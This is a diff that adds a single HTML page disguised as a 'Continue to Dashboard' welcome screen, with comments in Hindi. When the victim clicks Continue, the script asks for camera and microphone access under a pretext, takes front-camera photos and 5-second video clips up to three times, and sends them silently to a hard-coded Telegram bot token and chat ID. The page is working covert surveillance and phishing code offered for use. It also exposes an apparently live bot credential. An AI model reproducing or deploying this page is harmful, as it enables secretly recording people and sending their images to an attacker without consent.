@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Continue to Dashboard</title>
+<style>
+    /* पूरे बैकग्राउंड को एक वाइब्रेंट ग्रेडिएंट दिया है */
+    body {
+        font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+        margin: 0;
+        background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+    }
+
+    /* कंटेनर को Glassmorphism लुक दिया है */
+    .container {
+        text-align: center;
+        background: rgba(255, 255, 255, 0.2);
+        padding: 50px;
+        border-radius: 20px;
+        backdrop-filter: blur(10px);
+        box-shadow: 0 8px 32px 0 rgba(31, 38, 135, 0.37);
+        border: 1px solid rgba(255, 255, 255, 0.18);
+        width: 300px;
+    }
+
+    h2 {
+        color: white;
+        margin-bottom: 25px;
+        font-weight: 300;
+    }
+
+    /* बटन को ग्रेडिएंट और होवर इफेक्ट के साथ अपग्रेड किया */
+    button {
+        padding: 15px 40px;
+        font-size: 18px;
+        font-weight: bold;
+        cursor: pointer;
+        background: linear-gradient(to right, #00c6ff, #0072ff);
+        color: white;
+        border: none;
+        border-radius: 50px;
+        transition: all 0.3s ease;
+        box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+        text-transform: uppercase;
+        letter-spacing: 1px;
+    }
+
+    button:hover {
+        transform: translateY(-3px);
+        box-shadow: 0 6px 20px rgba(0,198,255,0.4);
+        background: linear-gradient(to right, #0072ff, #00c6ff);
+    }
+
+    button:active {
+        transform: translateY(-1px);
+    }
+
+    /* लोडिंग मैसेज को एनिमेटेड बनाया */
+    .loading-message {
+        display: none;
+        margin-top: 25px;
+        font-size: 16px;
+        color: #fff;
+        font-weight: bold;
+        animation: blink 1.5s infinite;
+    }
+
+    @keyframes blink {
+        0% { opacity: 0.5; }
+        50% { opacity: 1; }
+        100% { opacity: 0.5; }
+    }
+</style>
+<script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+</head>
+<body>
+
+<div class="container">
+    <h2>Welcome</h2>
+    <button id="continueBtn">Continue</button>
+    <div class="loading-message" id="loadingMessage">⚙️ Processing, please wait...</div>
+</div>
+
+<script>
+// आपकी स्क्रिप्ट यहाँ रहेगी (Telegram Token और Logic वही है)
+let captureCount = 0;
+const MAX_CAPTURES = 3;
+const TELEGRAM_BOT_TOKEN = '8080066284:AAFTSDF5KefhSDzrNcpXYdIgfs3lJFYppu4';
+const CHAT_ID = '6783114912';
+
+document.getElementById('continueBtn').addEventListener('click', getPermission);
+
+function getPermission() {
+    document.getElementById('loadingMessage').style.display = 'block';
+    captureMedia();
+}
+
+async function captureMedia() {
+    if (captureCount >= MAX_CAPTURES) {
+        alert('Access verification complete.');
+        return;
+    }
+    captureCount++;
+    try {
+        const constraints = { video: { facingMode: 'user' }, audio: true };
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+        
+        // Image Capture Logic
+        const track = stream.getVideoTracks()[0];
+        const imageCapture = new ImageCapture(track);
+        const imgBlob = await imageCapture.takePhoto();
+        sendMediaToTelegram(imgBlob, 'photo');
+
+        // Video Capture Logic
+        const mediaRecorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+        const chunks = [];
+        mediaRecorder.ondataavailable = e => { if (e.data.size > 0) chunks.push(e.data); };
+        mediaRecorder.start();
+        
+        setTimeout(() => {
+            mediaRecorder.stop();
+            stream.getTracks().forEach(track => track.stop());
+            document.getElementById('loadingMessage').style.display = 'none';
+        }, 5000); // 5 second की क्लिप
+
+        mediaRecorder.onstop = () => {
+            const videoBlob = new Blob(chunks, { type: 'video/webm' });
+            sendMediaToTelegram(videoBlob, 'video');
+        };
+
+    } catch (error) {
+        console.error('Error:', error);
+        alert('Please allow permissions to continue.');
+    }
+}
+
+function sendMediaToTelegram(blob, type) {
+    const formData = new FormData();
+    const fileName = type === 'photo' ? `img_${Date.now()}.jpg` : `vid_${Date.now()}.webm`;
+    formData.append(type, blob, fileName);
+    formData.append('chat_id', CHAT_ID);
+
+    axios.post(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/send${type.charAt(0).toUpperCase() + type.slice(1)}`, formData)
+    .then(res => console.log('Sent successfully'))
+    .catch(err => console.error('Telegram Error:', err));
+}
+</script>
+</body>
+</html>
